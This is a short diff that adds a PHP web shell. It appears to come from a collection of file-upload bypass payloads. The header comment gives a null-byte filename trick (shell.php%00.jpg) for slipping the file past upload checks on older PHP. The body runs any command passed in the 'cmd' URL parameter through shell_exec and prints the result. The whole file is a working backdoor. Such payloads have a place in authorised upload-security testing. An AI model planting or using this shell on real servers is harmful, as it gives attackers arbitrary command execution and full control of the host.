@@ -1,0 +1,13 @@
+<?php
+/**
+ * Null Byte Injection Bypass
+ * Filename: shell.php%00.jpg (or shell.php\x00.jpg)
+ * Technique: Null byte injection - server truncates filename at null byte
+ * Risk: CRITICAL
+ * Note: Effective on older PHP versions (< 5.3.4)
+ */
+
+if(isset($_GET['cmd'])){
+    echo "<pre>" . shell_exec($_GET['cmd']) . "</pre>";
+}
+?>
